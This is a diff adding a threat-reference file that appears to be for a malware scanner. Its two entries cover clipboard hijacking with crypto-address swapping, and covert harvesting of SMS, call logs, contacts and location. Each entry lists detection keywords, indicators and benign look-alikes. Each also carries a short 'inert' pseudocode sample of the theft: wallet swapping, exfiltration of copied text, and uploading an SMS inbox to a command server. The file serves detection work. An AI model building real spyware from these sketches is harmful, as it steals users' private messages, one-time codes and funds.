@@ -1,0 +1,30 @@
+# ByteLab Threat Reference Module: Spyware, Clipboard & Sensor Harvesting
+# Inert documentation, behavioral indicators, pseudocode, and benign disambiguation.
+
+[ENTRY]
+ID=SPY-001
+TITLE=Background Clipboard Hijacking & Crypto Address Swapping
+CATEGORY=CLIPBOARD_HARVESTER
+DEFAULT_SEVERITY=HIGH
+KEYWORDS=ClipboardManager,addPrimaryClipChangedListener,getPrimaryClip,Clipboard.GetText,SetText,bc1,0x,wallet,AddressRegex
+DESCRIPTION=Monitors the system clipboard continuously to harvest copied passwords/2FA codes or silently replace copied cryptocurrency wallet addresses with an attacker-controlled address.
+INDICATORS=Clipboard listener/polling combined with crypto-address regex replacement (`Clipboard.SetText`) or immediate network exfiltration of copied text.
+MALICIOUS_EXAMPLE=clipMgr.AddListener { val txt = primaryClipText(); if (btcRegex.matches(txt)) setPrimaryClip(attackerWallet); else exfiltrate(txt); } // Inert pseudocode
+BENIGN_EXAMPLE=Note-taking app or password manager providing a user-clicked "Paste" button or auto-clearing its own copied secret after 30 seconds.
+LEGITIMATE_EXPLANATIONS=Clipboard history managers, QR scanners, and password managers explicitly opened by the user.
+RECOMMENDATION=Check if clipboard content is read on background timers/listeners and either overwritten or sent over network connections.
+[/ENTRY]
+
+[ENTRY]
+ID=SPY-002
+TITLE=Unauthorized SMS, Call Log, Contact & Location Harvesting
+CATEGORY=SPYWARE
+DEFAULT_SEVERITY=HIGH
+KEYWORDS=Telephony.Sms,content://sms,CallLog.Calls,ContactsContract,LocationManager,getLastKnownLocation,SmsManager,MediaRecorder
+DESCRIPTION=Queries SMS inboxes (including OTP messages), call history, contacts, or continuous GPS/microphone streams and transmits collected PII silently to external servers.
+INDICATORS=Queries on `content://sms` or `ContactsContract` paired with background `Service`/`WorkManager` HTTP upload outside any declared messaging or backup UI.
+MALICIOUS_EXAMPLE=val c = contentResolver.query(Uri.parse("content://sms/inbox"), ...); uploadJson(c2Server, cursorToJson(c)); // Inert pseudocode
+BENIGN_EXAMPLE=Official SMS backup app or contact-sync client with runtime permission dialogs and user-initiated export/sync controls.
+LEGITIMATE_EXPLANATIONS=Dialer, SMS, contacts backup, or navigation apps with clear user-facing functionality matching requested permissions.
+RECOMMENDATION=Audit whether sensitive ContentResolver queries flow directly to remote endpoints without corresponding UI workflows.
+[/ENTRY]
